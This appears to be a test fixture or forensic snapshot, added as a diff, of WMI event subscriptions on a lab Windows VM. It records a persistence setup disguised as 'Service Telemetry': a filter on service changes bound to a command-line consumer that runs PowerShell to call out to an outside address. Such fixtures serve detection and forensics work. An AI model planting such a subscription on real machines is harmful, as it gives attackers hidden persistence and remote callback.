@@ -1,0 +1,44 @@
+{
+  "schema_version": "1.0",
+  "collected_at": "2026-11-20T09:05:00Z",
+  "host": {
+    "hostname": "NT230-LAB-W10",
+    "os": "Windows 10 22H2 (19045)",
+    "vm": true
+  },
+  "scope": [
+    "root\\subscription"
+  ],
+  "filters": [
+    {
+      "name": "Service Telemetry Push",
+      "namespace": "root\\subscription",
+      "event_namespace": "root\\cimv2",
+      "query": "SELECT * FROM __InstanceModificationEvent WITHIN 30 WHERE TargetInstance ISA 'Win32_Service'",
+      "query_language": "WQL",
+      "creator_sid": "S-1-5-32-544",
+      "creator_user": "BUILTIN\\Administrators"
+    }
+  ],
+  "consumers": [
+    {
+      "name": "Service Telemetry Action",
+      "namespace": "root\\subscription",
+      "class": "CommandLineEventConsumer",
+      "properties": {
+        "CommandLineTemplate": "powershell.exe -NoP -Command \"Invoke-RestMethod http://198.51.100.23/api\""
+      },
+      "creator_sid": "S-1-5-32-544",
+      "creator_user": "BUILTIN\\Administrators"
+    }
+  ],
+  "bindings": [
+    {
+      "filter_name": "Service Telemetry Push",
+      "filter_namespace": "root\\subscription",
+      "consumer_name": "Service Telemetry Action",
+      "consumer_namespace": "root\\subscription",
+      "creator_sid": "S-1-5-32-544"
+    }
+  ]
+}
